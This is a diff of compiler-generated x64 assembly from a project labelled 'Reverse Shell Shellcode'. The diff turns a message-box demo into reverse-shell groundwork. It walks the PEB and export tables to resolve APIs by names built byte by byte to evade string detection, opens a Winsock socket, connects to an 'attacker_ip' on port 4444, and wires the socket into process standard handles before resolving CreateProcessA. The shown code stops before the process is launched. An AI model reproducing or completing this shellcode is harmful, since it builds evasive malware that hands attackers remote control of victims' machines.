@@ -7,6 +7,7 @@ _BSS	SEGMENT
 _Avx2WmemEnabledWeakValue DD 01H DUP (?)
 _BSS	ENDS
 PUBLIC	?custom_wcscmp@@YAHPEB_W0@Z			; custom_wcscmp
+PUBLIC	?custom_memset@@YAPEAXPEAXH_K@Z			; custom_memset
 PUBLIC	?GetPEB@@YAPEAU_PEB@@XZ				; GetPEB
 PUBLIC	?GetModuleByName@@YAPEAXPEA_WPEAU_PEB@@@Z	; GetModuleByName
 PUBLIC	?GetFunctionByName@@YAPEAXPEAXPEAD@Z		; GetFunctionByName
@@ -64,20 +65,67 @@ $LN3@custom_wcs:
 _TEXT	ENDS
 ; Function compile flags: /Odtp
 _TEXT	SEGMENT
+byte_val$ = 0
+ptr$ = 8
+dest$ = 32
+value$ = 40
+count$ = 48
+?custom_memset@@YAPEAXPEAXH_K@Z PROC			; custom_memset
+; File C:\Users\Sonny\Documents\Malware\Reverse Shell Shellcode\get_peb.h
+; Line 11
+$LN5:
+	mov	QWORD PTR [rsp+24], r8
+	mov	DWORD PTR [rsp+16], edx
+	mov	QWORD PTR [rsp+8], rcx
+	sub	rsp, 24
+; Line 12
+	mov	rax, QWORD PTR dest$[rsp]
+	mov	QWORD PTR ptr$[rsp], rax
+; Line 13
+	movzx	eax, BYTE PTR value$[rsp]
+	mov	BYTE PTR byte_val$[rsp], al
+$LN2@custom_mem:
+; Line 15
+	cmp	QWORD PTR count$[rsp], 0
+	jbe	SHORT $LN3@custom_mem
+; Line 16
+	mov	rax, QWORD PTR ptr$[rsp]
+	movzx	ecx, BYTE PTR byte_val$[rsp]
+	mov	BYTE PTR [rax], cl
+; Line 17
+	mov	rax, QWORD PTR ptr$[rsp]
+	inc	rax
+	mov	QWORD PTR ptr$[rsp], rax
+; Line 18
+	mov	rax, QWORD PTR count$[rsp]
+	dec	rax
+	mov	QWORD PTR count$[rsp], rax
+; Line 19
+	jmp	SHORT $LN2@custom_mem
+$LN3@custom_mem:
+; Line 21
+	mov	rax, QWORD PTR dest$[rsp]
+; Line 22
+	add	rsp, 24
+	ret	0
+?custom_memset@@YAPEAXPEAXH_K@Z ENDP			; custom_memset
+_TEXT	ENDS
+; Function compile flags: /Odtp
+_TEXT	SEGMENT
 peb$ = 0
 ?GetPEB@@YAPEAU_PEB@@XZ PROC				; GetPEB
 ; File C:\Users\Sonny\Documents\Malware\Reverse Shell Shellcode\get_peb.h
-; Line 12
+; Line 25
 $LN3:
 	sub	rsp, 24
-; Line 13
+; Line 26
 	mov	QWORD PTR peb$[rsp], 0
-; Line 15
+; Line 28
 	mov	rax, QWORD PTR gs:[96]
 	mov	QWORD PTR peb$[rsp], rax
-; Line 19
+; Line 32
 	mov	rax, QWORD PTR peb$[rsp]
-; Line 20
+; Line 33
 	add	rsp, 24
 	ret	0
 ?GetPEB@@YAPEAU_PEB@@XZ ENDP				; GetPEB
@@ -102,63 +150,63 @@ moduleName$ = 160
 peb$ = 168
 ?GetModuleByName@@YAPEAXPEA_WPEAU_PEB@@@Z PROC		; GetModuleByName
 ; File C:\Users\Sonny\Documents\Malware\Reverse Shell Shellcode\get_peb.h
-; Line 23
+; Line 36
 $LN15:
 	mov	QWORD PTR [rsp+16], rdx
 	mov	QWORD PTR [rsp+8], rcx
 	push	rsi
 	push	rdi
 	sub	rsp, 136				; 00000088H
-; Line 24
+; Line 37
 	mov	rax, QWORD PTR peb$[rsp]
 	mov	rax, QWORD PTR [rax+24]
 	mov	QWORD PTR ldr$[rsp], rax
-; Line 25
+; Line 38
 	lea	rax, QWORD PTR list$[rsp]
 	mov	rcx, QWORD PTR ldr$[rsp]
 	mov	rdi, rax
 	lea	rsi, QWORD PTR [rcx+16]
 	mov	ecx, 16
 	rep movsb
-; Line 26
+; Line 39
 	mov	rax, QWORD PTR list$[rsp]
 	mov	QWORD PTR Flink$[rsp], rax
-; Line 27
+; Line 40
 	mov	rax, QWORD PTR Flink$[rsp]
 	mov	QWORD PTR pldrDTE$[rsp], rax
-; Line 28
+; Line 41
 	mov	rax, QWORD PTR pldrDTE$[rsp]
 	mov	QWORD PTR currentModule$[rsp], rax
-; Line 30
+; Line 43
 	mov	rax, QWORD PTR currentModule$[rsp]
 	mov	rax, QWORD PTR [rax+96]
 	mov	QWORD PTR currentName$[rsp], rax
-; Line 31
+; Line 44
 	mov	rdx, QWORD PTR moduleName$[rsp]
 	mov	rcx, QWORD PTR currentName$[rsp]
 	call	?custom_wcscmp@@YAHPEB_W0@Z		; custom_wcscmp
 	mov	DWORD PTR status$[rsp], eax
-; Line 32
+; Line 45
 	cmp	DWORD PTR status$[rsp], 0
 	jne	SHORT $LN7@GetModuleB
-; Line 33
+; Line 46
 	mov	rax, QWORD PTR currentModule$[rsp]
 	jmp	$LN1@GetModuleB
 $LN7@GetModuleB:
-; Line 35
+; Line 48
 	mov	rax, QWORD PTR currentModule$[rsp]
 	mov	rax, QWORD PTR [rax]
 	mov	QWORD PTR currentModule$[rsp], rax
 $LN2@GetModuleB:
-; Line 38
+; Line 51
 	mov	rax, QWORD PTR pldrDTE$[rsp]
 	cmp	QWORD PTR currentModule$[rsp], rax
 	je	$LN3@GetModuleB
-; Line 40
+; Line 53
 	mov	rax, QWORD PTR currentModule$[rsp]
 	mov	rax, QWORD PTR [rax+96]
 	mov	QWORD PTR currentName$[rsp], rax
-; Line 42
+; Line 55
 	mov	DWORD PTR i$1[rsp], 0
 	jmp	SHORT $LN6@GetModuleB
 $LN4@GetModuleB:
@@ -176,7 +224,7 @@ $LN6@GetModuleB:
 	movzx	eax, WORD PTR [rcx+rax*2]
 	test	eax, eax
 	je	$LN5@GetModuleB
-; Line 44
+; Line 57
 	movsxd	rax, DWORD PTR i$1[rsp]
 	mov	rcx, QWORD PTR currentName$[rsp]
 	movzx	eax, WORD PTR [rcx+rax*2]
@@ -208,7 +256,7 @@ $LN11@GetModuleB:
 $LN12@GetModuleB:
 	movzx	eax, WORD PTR tv144[rsp]
 	mov	WORD PTR c1$2[rsp], ax
-; Line 45
+; Line 58
 	movsxd	rax, DWORD PTR i$1[rsp]
 	mov	rcx, QWORD PTR moduleName$[rsp]
 	movzx	eax, WORD PTR [rcx+rax*2]
@@ -240,18 +288,18 @@ $LN13@GetModuleB:
 $LN14@GetModuleB:
 	movzx	eax, WORD PTR tv168[rsp]
 	mov	WORD PTR c2$3[rsp], ax
-; Line 46
+; Line 59
 	movzx	eax, WORD PTR c1$2[rsp]
 	movzx	ecx, WORD PTR c2$3[rsp]
 	cmp	eax, ecx
 	je	SHORT $LN8@GetModuleB
-; Line 47
+; Line 60
 	jmp	SHORT $LN5@GetModuleB
 $LN8@GetModuleB:
-; Line 49
+; Line 62
 	jmp	$LN4@GetModuleB
 $LN5@GetModuleB:
-; Line 51
+; Line 64
 	movsxd	rax, DWORD PTR i$1[rsp]
 	mov	rcx, QWORD PTR currentName$[rsp]
 	movzx	eax, WORD PTR [rcx+rax*2]
@@ -262,22 +310,22 @@ $LN5@GetModuleB:
 	movzx	eax, WORD PTR [rcx+rax*2]
 	test	eax, eax
 	jne	SHORT $LN9@GetModuleB
-; Line 53
+; Line 66
 	mov	rax, QWORD PTR currentModule$[rsp]
 	mov	rax, QWORD PTR [rax+48]
 	jmp	SHORT $LN1@GetModuleB
 $LN9@GetModuleB:
-; Line 55
+; Line 68
 	mov	rax, QWORD PTR currentModule$[rsp]
 	mov	rax, QWORD PTR [rax]
 	mov	QWORD PTR currentModule$[rsp], rax
-; Line 56
+; Line 69
 	jmp	$LN2@GetModuleB
 $LN3@GetModuleB:
-; Line 58
+; Line 71
 	xor	eax, eax
 $LN1@GetModuleB:
-; Line 59
+; Line 72
 	add	rsp, 136				; 00000088H
 	pop	rdi
 	pop	rsi
@@ -304,60 +352,60 @@ moduleBaseAddress$ = 128
 functionName$ = 136
 ?GetFunctionByName@@YAPEAXPEAXPEAD@Z PROC		; GetFunctionByName
 ; File C:\Users\Sonny\Documents\Malware\Reverse Shell Shellcode\get_peb.h
-; Line 63
+; Line 76
 $LN12:
 	mov	QWORD PTR [rsp+16], rdx
 	mov	QWORD PTR [rsp+8], rcx
 	sub	rsp, 120				; 00000078H
-; Line 64
+; Line 77
 	mov	rax, QWORD PTR moduleBaseAddress$[rsp]
 	mov	QWORD PTR idh$[rsp], rax
-; Line 66
+; Line 79
 	mov	rax, QWORD PTR idh$[rsp]
 	movsxd	rax, DWORD PTR [rax+60]
 	mov	rcx, QWORD PTR moduleBaseAddress$[rsp]
 	add	rcx, rax
 	mov	rax, rcx
 	mov	QWORD PTR inth$[rsp], rax
-; Line 68
+; Line 81
 	mov	eax, 8
 	imul	rax, rax, 0
 	mov	rcx, QWORD PTR inth$[rsp]
 	mov	rax, QWORD PTR [rcx+rax+136]
 	mov	QWORD PTR exportDirectory$[rsp], rax
-; Line 70
+; Line 83
 	cmp	DWORD PTR exportDirectory$[rsp], 0
 	jne	SHORT $LN8@GetFunctio
-; Line 71
+; Line 84
 	xor	eax, eax
 	jmp	$LN1@GetFunctio
 $LN8@GetFunctio:
-; Line 74
+; Line 87
 	mov	eax, DWORD PTR exportDirectory$[rsp]
 	mov	DWORD PTR exportDirectoryVirtualAddress$[rsp], eax
-; Line 76
+; Line 89
 	mov	eax, DWORD PTR exportDirectoryVirtualAddress$[rsp]
 	mov	rcx, QWORD PTR moduleBaseAddress$[rsp]
 	add	rcx, rax
 	mov	rax, rcx
 	mov	QWORD PTR exportDescriptor$[rsp], rax
-; Line 78
+; Line 91
 	mov	rax, QWORD PTR exportDescriptor$[rsp]
 	mov	eax, DWORD PTR [rax+28]
 	mov	DWORD PTR addressOfFunctions$[rsp], eax
-; Line 79
+; Line 92
 	mov	rax, QWORD PTR exportDescriptor$[rsp]
 	mov	eax, DWORD PTR [rax+36]
 	mov	DWORD PTR addressOfNameOrdinals$[rsp], eax
-; Line 80
+; Line 93
 	mov	rax, QWORD PTR exportDescriptor$[rsp]
 	mov	eax, DWORD PTR [rax+32]
 	mov	DWORD PTR addressOfNames$[rsp], eax
-; Line 83
+; Line 96
 	mov	rax, QWORD PTR exportDescriptor$[rsp]
 	mov	eax, DWORD PTR [rax+20]
 	mov	QWORD PTR namesCount$[rsp], rax
-; Line 85
+; Line 98
 	mov	QWORD PTR i$2[rsp], 0
 	jmp	SHORT $LN4@GetFunctio
 $LN2@GetFunctio:
@@ -368,7 +416,7 @@ $LN4@GetFunctio:
 	mov	rax, QWORD PTR namesCount$[rsp]
 	cmp	QWORD PTR i$2[rsp], rax
 	jae	$LN3@GetFunctio
-; Line 86
+; Line 99
 	mov	eax, DWORD PTR addressOfFunctions$[rsp]
 	mov	rcx, QWORD PTR moduleBaseAddress$[rsp]
 	add	rcx, rax
@@ -376,7 +424,7 @@ $LN4@GetFunctio:
 	mov	rcx, QWORD PTR i$2[rsp]
 	lea	rax, QWORD PTR [rax+rcx*4]
 	mov	QWORD PTR addressOfFunctionsRVAi$5[rsp], rax
-; Line 87
+; Line 100
 	mov	eax, DWORD PTR addressOfNames$[rsp]
 	mov	rcx, QWORD PTR moduleBaseAddress$[rsp]
 	add	rcx, rax
@@ -384,12 +432,12 @@ $LN4@GetFunctio:
 	mov	rcx, QWORD PTR i$2[rsp]
 	lea	rax, QWORD PTR [rax+rcx*4]
 	mov	QWORD PTR addressOfNamesRVAi$4[rsp], rax
-; Line 88
+; Line 101
 	mov	rax, QWORD PTR addressOfNamesRVAi$4[rsp]
 	mov	eax, DWORD PTR [rax]
 	add	rax, QWORD PTR moduleBaseAddress$[rsp]
 	mov	QWORD PTR name$3[rsp], rax
-; Line 94
+; Line 107
 	mov	DWORD PTR j$1[rsp], 0
 	jmp	SHORT $LN7@GetFunctio
 $LN5@GetFunctio:
@@ -407,7 +455,7 @@ $LN7@GetFunctio:
 	movsx	eax, BYTE PTR [rcx+rax]
 	test	eax, eax
 	je	SHORT $LN6@GetFunctio
-; Line 100
+; Line 113
 	movsxd	rax, DWORD PTR j$1[rsp]
 	mov	rcx, QWORD PTR name$3[rsp]
 	movsx	eax, BYTE PTR [rcx+rax]
@@ -416,13 +464,13 @@ $LN7@GetFunctio:
 	movsx	ecx, BYTE PTR [rdx+rcx]
 	cmp	eax, ecx
 	je	SHORT $LN9@GetFunctio
-; Line 101
+; Line 114
 	jmp	SHORT $LN6@GetFunctio
 $LN9@GetFunctio:
-; Line 103
+; Line 116
 	jmp	SHORT $LN5@GetFunctio
 $LN6@GetFunctio:
-; Line 105
+; Line 118
 	movsxd	rax, DWORD PTR j$1[rsp]
 	mov	rcx, QWORD PTR name$3[rsp]
 	movsx	eax, BYTE PTR [rcx+rax]
@@ -433,49 +481,69 @@ $LN6@GetFunctio:
 	movsx	eax, BYTE PTR [rcx+rax]
 	test	eax, eax
 	jne	SHORT $LN10@GetFunctio
-; Line 107
+; Line 120
 	mov	rax, QWORD PTR addressOfFunctionsRVAi$5[rsp]
 	mov	eax, DWORD PTR [rax]
 	add	rax, QWORD PTR moduleBaseAddress$[rsp]
 	jmp	SHORT $LN1@GetFunctio
 $LN10@GetFunctio:
-; Line 109
+; Line 122
 	mov	DWORD PTR j$1[rsp], 0
-; Line 112
+; Line 125
 	jmp	$LN2@GetFunctio
 $LN3@GetFunctio:
-; Line 116
+; Line 129
 	xor	eax, eax
 $LN1@GetFunctio:
-; Line 117
+; Line 130
 	add	rsp, 120				; 00000078H
 	ret	0
 ?GetFunctionByName@@YAPEAXPEAXPEAD@Z ENDP		; GetFunctionByName
 _TEXT	ENDS
 ; Function compile flags: /Odtp
 _TEXT	SEGMENT
-user32_dll_name$ = 32
-messageBoxWStr$ = 48
-loadLibraryAStr$ = 64
-getProcAddressStr$ = 80
-msg_title$ = 96
-msg_content$ = 112
-kernel32_dll_name$ = 136
-kernel32$ = 168
-result$ = 176
-peb$ = 184
-getProcAddress$ = 192
-loadLibraryA$ = 200
-_LoadLibraryA$ = 208
-user32$ = 216
-_GetProcAddress$ = 224
-MessageBoxW$ = 232
-_MessageBoxW$ = 240
+htonsStr$ = 48
+connectStr$ = 56
+inet_addrStr$ = 64
+attacker_ip$ = 80
+user32_dll_name$ = 96
+ws2_32Str$ = 112
+wsaStartupStr$ = 128
+WSASocketAStr$ = 144
+messageBoxWStr$ = 160
+loadLibraryAStr$ = 176
+getProcAddressStr$ = 192
+createProcessAStr$ = 208
+version$ = 224
+_GetProcAddress$ = 232
+ws2_32$ = 240
+mysocket$ = 248
+kernel32_dll_name$ = 256
+WSAStartup_result$ = 288
+attacker_port$ = 292
+connect_result$ = 296
+kernel32$ = 304
+_LoadLibraryA$ = 312
+getProcAddress$ = 320
+loadLibraryA$ = 328
+user32$ = 336
+MessageBoxW$ = 344
+_WSAStartup$ = 352
+_inet_addr$ = 360
+_htons$ = 368
+_WSASocketA$ = 376
+_connect$ = 384
+sa$ = 392
+peb$ = 408
+_MessageBoxW$ = 416
+_CreateProcessA$ = 424
+si$ = 432
+wsaData$ = 544
 main	PROC
 ; File C:\Users\Sonny\Documents\Malware\Reverse Shell Shellcode\main.cpp
 ; Line 8
-$LN3:
-	sub	rsp, 264				; 00000108H
+$LN5:
+	sub	rsp, 968				; 000003c8H
 ; Line 9
 	call	?GetPEB@@YAPEAU_PEB@@XZ			; GetPEB
 	mov	QWORD PTR peb$[rsp], rax
@@ -594,55 +662,202 @@ $LN3:
 ; Line 62
 	mov	rax, QWORD PTR MessageBoxW$[rsp]
 	mov	QWORD PTR _MessageBoxW$[rsp], rax
-; Line 67
-	mov	eax, 73					; 00000049H
-	mov	WORD PTR msg_content$[rsp], ax
-	mov	eax, 32					; 00000020H
-	mov	WORD PTR msg_content$[rsp+2], ax
-	mov	eax, 100				; 00000064H
-	mov	WORD PTR msg_content$[rsp+4], ax
-	mov	eax, 105				; 00000069H
-	mov	WORD PTR msg_content$[rsp+6], ax
-	mov	eax, 100				; 00000064H
-	mov	WORD PTR msg_content$[rsp+8], ax
-	mov	eax, 32					; 00000020H
-	mov	WORD PTR msg_content$[rsp+10], ax
-	mov	eax, 105				; 00000069H
-	mov	WORD PTR msg_content$[rsp+12], ax
-	mov	eax, 116				; 00000074H
-	mov	WORD PTR msg_content$[rsp+14], ax
-	mov	eax, 33					; 00000021H
-	mov	WORD PTR msg_content$[rsp+16], ax
-	xor	eax, eax
-	mov	WORD PTR msg_content$[rsp+18], ax
-; Line 68
-	mov	eax, 72					; 00000048H
-	mov	WORD PTR msg_title$[rsp], ax
-	mov	eax, 111				; 0000006fH
-	mov	WORD PTR msg_title$[rsp+2], ax
-	mov	eax, 111				; 0000006fH
-	mov	WORD PTR msg_title$[rsp+4], ax
-	mov	eax, 114				; 00000072H
-	mov	WORD PTR msg_title$[rsp+6], ax
-	mov	eax, 97					; 00000061H
-	mov	WORD PTR msg_title$[rsp+8], ax
-	mov	eax, 121				; 00000079H
-	mov	WORD PTR msg_title$[rsp+10], ax
-	mov	eax, 33					; 00000021H
-	mov	WORD PTR msg_title$[rsp+12], ax
-	xor	eax, eax
-	mov	WORD PTR msg_title$[rsp+14], ax
-; Line 70
-	xor	r9d, r9d
-	lea	r8, QWORD PTR msg_title$[rsp]
-	lea	rdx, QWORD PTR msg_content$[rsp]
-	xor	ecx, ecx
-	call	QWORD PTR _MessageBoxW$[rsp]
-	mov	DWORD PTR result$[rsp], eax
 ; Line 73
-	xor	eax, eax
+	mov	BYTE PTR attacker_ip$[rsp], 49		; 00000031H
+	mov	BYTE PTR attacker_ip$[rsp+1], 50	; 00000032H
+	mov	BYTE PTR attacker_ip$[rsp+2], 55	; 00000037H
+	mov	BYTE PTR attacker_ip$[rsp+3], 46	; 0000002eH
+	mov	BYTE PTR attacker_ip$[rsp+4], 48	; 00000030H
+	mov	BYTE PTR attacker_ip$[rsp+5], 46	; 0000002eH
+	mov	BYTE PTR attacker_ip$[rsp+6], 48	; 00000030H
+	mov	BYTE PTR attacker_ip$[rsp+7], 46	; 0000002eH
+	mov	BYTE PTR attacker_ip$[rsp+8], 49	; 00000031H
+	mov	BYTE PTR attacker_ip$[rsp+9], 0
 ; Line 74
-	add	rsp, 264				; 00000108H
+	mov	DWORD PTR attacker_port$[rsp], 4444	; 0000115cH
+; Line 78
+	mov	BYTE PTR ws2_32Str$[rsp], 87		; 00000057H
+	mov	BYTE PTR ws2_32Str$[rsp+1], 115		; 00000073H
+	mov	BYTE PTR ws2_32Str$[rsp+2], 50		; 00000032H
+	mov	BYTE PTR ws2_32Str$[rsp+3], 95		; 0000005fH
+	mov	BYTE PTR ws2_32Str$[rsp+4], 51		; 00000033H
+	mov	BYTE PTR ws2_32Str$[rsp+5], 50		; 00000032H
+	mov	BYTE PTR ws2_32Str$[rsp+6], 46		; 0000002eH
+	mov	BYTE PTR ws2_32Str$[rsp+7], 100		; 00000064H
+	mov	BYTE PTR ws2_32Str$[rsp+8], 108		; 0000006cH
+	mov	BYTE PTR ws2_32Str$[rsp+9], 108		; 0000006cH
+	mov	BYTE PTR ws2_32Str$[rsp+10], 0
+; Line 79
+	lea	rcx, QWORD PTR ws2_32Str$[rsp]
+	call	QWORD PTR _LoadLibraryA$[rsp]
+	mov	QWORD PTR ws2_32$[rsp], rax
+; Line 81
+	mov	BYTE PTR version$[rsp], 50		; 00000032H
+	mov	BYTE PTR version$[rsp+1], 46		; 0000002eH
+	mov	BYTE PTR version$[rsp+2], 50		; 00000032H
+; Line 85
+	mov	BYTE PTR wsaStartupStr$[rsp], 87	; 00000057H
+	mov	BYTE PTR wsaStartupStr$[rsp+1], 83	; 00000053H
+	mov	BYTE PTR wsaStartupStr$[rsp+2], 65	; 00000041H
+	mov	BYTE PTR wsaStartupStr$[rsp+3], 83	; 00000053H
+	mov	BYTE PTR wsaStartupStr$[rsp+4], 116	; 00000074H
+	mov	BYTE PTR wsaStartupStr$[rsp+5], 97	; 00000061H
+	mov	BYTE PTR wsaStartupStr$[rsp+6], 114	; 00000072H
+	mov	BYTE PTR wsaStartupStr$[rsp+7], 116	; 00000074H
+	mov	BYTE PTR wsaStartupStr$[rsp+8], 117	; 00000075H
+	mov	BYTE PTR wsaStartupStr$[rsp+9], 112	; 00000070H
+	mov	BYTE PTR wsaStartupStr$[rsp+10], 0
+; Line 93
+	lea	rdx, QWORD PTR wsaStartupStr$[rsp]
+	mov	rcx, QWORD PTR ws2_32$[rsp]
+	call	QWORD PTR _GetProcAddress$[rsp]
+	mov	QWORD PTR _WSAStartup$[rsp], rax
+; Line 96
+	lea	rdx, QWORD PTR wsaData$[rsp]
+	mov	cx, 514					; 00000202H
+	call	QWORD PTR _WSAStartup$[rsp]
+	mov	DWORD PTR WSAStartup_result$[rsp], eax
+; Line 98
+	cmp	DWORD PTR WSAStartup_result$[rsp], 0
+	je	SHORT $LN2@main
+; Line 99
+	mov	eax, 1
+	jmp	$LN1@main
+$LN2@main:
+; Line 103
+	mov	eax, 2
+	mov	WORD PTR sa$[rsp], ax
+; Line 114
+	mov	BYTE PTR inet_addrStr$[rsp], 105	; 00000069H
+	mov	BYTE PTR inet_addrStr$[rsp+1], 110	; 0000006eH
+	mov	BYTE PTR inet_addrStr$[rsp+2], 101	; 00000065H
+	mov	BYTE PTR inet_addrStr$[rsp+3], 116	; 00000074H
+	mov	BYTE PTR inet_addrStr$[rsp+4], 95	; 0000005fH
+	mov	BYTE PTR inet_addrStr$[rsp+5], 97	; 00000061H
+	mov	BYTE PTR inet_addrStr$[rsp+6], 100	; 00000064H
+	mov	BYTE PTR inet_addrStr$[rsp+7], 100	; 00000064H
+	mov	BYTE PTR inet_addrStr$[rsp+8], 114	; 00000072H
+	mov	BYTE PTR inet_addrStr$[rsp+9], 0
+; Line 115
+	mov	BYTE PTR htonsStr$[rsp], 104		; 00000068H
+	mov	BYTE PTR htonsStr$[rsp+1], 116		; 00000074H
+	mov	BYTE PTR htonsStr$[rsp+2], 111		; 0000006fH
+	mov	BYTE PTR htonsStr$[rsp+3], 110		; 0000006eH
+	mov	BYTE PTR htonsStr$[rsp+4], 115		; 00000073H
+	mov	BYTE PTR htonsStr$[rsp+5], 0
+; Line 116
+	lea	rdx, QWORD PTR inet_addrStr$[rsp]
+	mov	rcx, QWORD PTR ws2_32$[rsp]
+	call	QWORD PTR _GetProcAddress$[rsp]
+	mov	QWORD PTR _inet_addr$[rsp], rax
+; Line 117
+	lea	rdx, QWORD PTR htonsStr$[rsp]
+	mov	rcx, QWORD PTR ws2_32$[rsp]
+	call	QWORD PTR _GetProcAddress$[rsp]
+	mov	QWORD PTR _htons$[rsp], rax
+; Line 119
+	lea	rcx, QWORD PTR attacker_ip$[rsp]
+	call	QWORD PTR _inet_addr$[rsp]
+	mov	DWORD PTR sa$[rsp+4], eax
+; Line 120
+	movzx	ecx, WORD PTR attacker_port$[rsp]
+	call	QWORD PTR _htons$[rsp]
+	mov	WORD PTR sa$[rsp+2], ax
+; Line 131
+	mov	BYTE PTR connectStr$[rsp], 99		; 00000063H
+	mov	BYTE PTR connectStr$[rsp+1], 111	; 0000006fH
+	mov	BYTE PTR connectStr$[rsp+2], 110	; 0000006eH
+	mov	BYTE PTR connectStr$[rsp+3], 110	; 0000006eH
+	mov	BYTE PTR connectStr$[rsp+4], 101	; 00000065H
+	mov	BYTE PTR connectStr$[rsp+5], 99		; 00000063H
+	mov	BYTE PTR connectStr$[rsp+6], 116	; 00000074H
+	mov	BYTE PTR connectStr$[rsp+7], 0
+; Line 132
+	lea	rdx, QWORD PTR connectStr$[rsp]
+	mov	rcx, QWORD PTR ws2_32$[rsp]
+	call	QWORD PTR _GetProcAddress$[rsp]
+	mov	QWORD PTR _connect$[rsp], rax
+; Line 145
+	mov	BYTE PTR WSASocketAStr$[rsp], 87	; 00000057H
+	mov	BYTE PTR WSASocketAStr$[rsp+1], 83	; 00000053H
+	mov	BYTE PTR WSASocketAStr$[rsp+2], 65	; 00000041H
+	mov	BYTE PTR WSASocketAStr$[rsp+3], 83	; 00000053H
+	mov	BYTE PTR WSASocketAStr$[rsp+4], 111	; 0000006fH
+	mov	BYTE PTR WSASocketAStr$[rsp+5], 99	; 00000063H
+	mov	BYTE PTR WSASocketAStr$[rsp+6], 107	; 0000006bH
+	mov	BYTE PTR WSASocketAStr$[rsp+7], 101	; 00000065H
+	mov	BYTE PTR WSASocketAStr$[rsp+8], 116	; 00000074H
+	mov	BYTE PTR WSASocketAStr$[rsp+9], 65	; 00000041H
+	mov	BYTE PTR WSASocketAStr$[rsp+10], 0
+; Line 146
+	lea	rdx, QWORD PTR WSASocketAStr$[rsp]
+	mov	rcx, QWORD PTR ws2_32$[rsp]
+	call	QWORD PTR _GetProcAddress$[rsp]
+	mov	QWORD PTR _WSASocketA$[rsp], rax
+; Line 148
+	mov	DWORD PTR [rsp+40], 0
+	mov	DWORD PTR [rsp+32], 0
+	xor	r9d, r9d
+	mov	r8d, 6
+	mov	edx, 1
+	mov	ecx, 2
+	call	QWORD PTR _WSASocketA$[rsp]
+	mov	QWORD PTR mysocket$[rsp], rax
+; Line 149
+	mov	r8d, 16
+	lea	rdx, QWORD PTR sa$[rsp]
+	mov	rcx, QWORD PTR mysocket$[rsp]
+	call	QWORD PTR _connect$[rsp]
+	mov	DWORD PTR connect_result$[rsp], eax
+; Line 151
+	cmp	DWORD PTR connect_result$[rsp], 0
+	je	SHORT $LN3@main
+; Line 152
+	mov	eax, 1
+	jmp	$LN1@main
+$LN3@main:
+; Line 156
+	mov	r8d, 104				; 00000068H
+	xor	edx, edx
+	lea	rcx, QWORD PTR si$[rsp]
+	call	?custom_memset@@YAPEAXPEAXH_K@Z		; custom_memset
+; Line 158
+	mov	DWORD PTR si$[rsp+60], 256		; 00000100H
+; Line 159
+	mov	rax, QWORD PTR mysocket$[rsp]
+	mov	QWORD PTR si$[rsp+80], rax
+; Line 160
+	mov	rax, QWORD PTR mysocket$[rsp]
+	mov	QWORD PTR si$[rsp+88], rax
+; Line 161
+	mov	rax, QWORD PTR mysocket$[rsp]
+	mov	QWORD PTR si$[rsp+96], rax
+; Line 180
+	mov	BYTE PTR createProcessAStr$[rsp], 67	; 00000043H
+	mov	BYTE PTR createProcessAStr$[rsp+1], 114	; 00000072H
+	mov	BYTE PTR createProcessAStr$[rsp+2], 101	; 00000065H
+	mov	BYTE PTR createProcessAStr$[rsp+3], 97	; 00000061H
+	mov	BYTE PTR createProcessAStr$[rsp+4], 116	; 00000074H
+	mov	BYTE PTR createProcessAStr$[rsp+5], 101	; 00000065H
+	mov	BYTE PTR createProcessAStr$[rsp+6], 80	; 00000050H
+	mov	BYTE PTR createProcessAStr$[rsp+7], 114	; 00000072H
+	mov	BYTE PTR createProcessAStr$[rsp+8], 111	; 0000006fH
+	mov	BYTE PTR createProcessAStr$[rsp+9], 99	; 00000063H
+	mov	BYTE PTR createProcessAStr$[rsp+10], 101 ; 00000065H
+	mov	BYTE PTR createProcessAStr$[rsp+11], 115 ; 00000073H
+	mov	BYTE PTR createProcessAStr$[rsp+12], 115 ; 00000073H
+	mov	BYTE PTR createProcessAStr$[rsp+13], 65	; 00000041H
+	mov	BYTE PTR createProcessAStr$[rsp+14], 0
+; Line 181
+	lea	rdx, QWORD PTR createProcessAStr$[rsp]
+	mov	rcx, QWORD PTR kernel32$[rsp]
+	call	QWORD PTR _GetProcAddress$[rsp]
+	mov	QWORD PTR _CreateProcessA$[rsp], rax
+; Line 183
+	xor	eax, eax
+$LN1@main:
+; Line 184
+	add	rsp, 968				; 000003c8H
 	ret	0
 main	ENDP
 _TEXT	ENDS
